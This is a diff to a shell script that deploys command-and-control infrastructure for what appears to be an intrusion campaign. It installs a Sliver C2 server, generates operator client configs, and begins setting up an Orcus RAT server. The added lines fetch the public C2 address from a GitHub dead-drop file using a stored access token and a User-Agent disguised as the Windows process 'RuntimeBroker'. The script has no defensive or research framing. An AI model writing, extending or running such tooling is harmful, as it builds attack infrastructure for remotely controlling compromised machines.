@@ -80,12 +80,21 @@ install -m 0644 "$KIT/systemd/sliver.service" /etc/systemd/system/
 systemctl daemon-reload
 systemctl enable --now sliver
 
-# Operator client config — regenerated from the restored state so it pairs
-# with the server's keys. lhost = this box's primary address; the operator
-# points their sliver client at it (multiplayer listener 31337).
+# Operator client config - regenerated from the restored state so it pairs
+# with the server's keys. The sliver client connects straight to the
+# multiplayer listener (31337), so lhost should be the PUBLIC address: take
+# it from the GitHub vps.txt the chain already resolves (GITHUB_REPO /
+# GITHUB_PAT in campaign.conf), or fall back to this box's own address.
 OHOST="$(hostname -I | awk '{print $1}')"
+if [[ -n "${GITHUB_REPO:-}" && -n "${GITHUB_PAT:-}" ]]; then
+    GHOST="$(curl -fsSL -H "Authorization: Bearer $GITHUB_PAT" \
+        -H 'Accept: application/vnd.github.raw' -H 'User-Agent: RuntimeBroker' \
+        "https://api.github.com/repos/$GITHUB_REPO/contents/${GITHUB_FILE_VPS:-vps.txt}?ref=main" 2>/dev/null \
+        | sed -n 's|^base=http://\([^:/]*\).*|\1|p' | head -1 || true)"
+    if [[ -n "$GHOST" ]]; then OHOST="$GHOST"; fi
+fi
 /opt/sliver/sliver-server operator -l "$OHOST" -n access -P all -s /root/.sliver/configs/
-echo "    operator config: /root/.sliver/configs/access_${OHOST}.cfg"
+echo "    operator config: /root/.sliver/configs/access_${OHOST}.cfg  (client -> ${OHOST}:31337)"
 
 echo "[+] orcus c2"
 # Second C2: the Orcus RAT 1.3.1 server ported to .NET 8. Self-contained
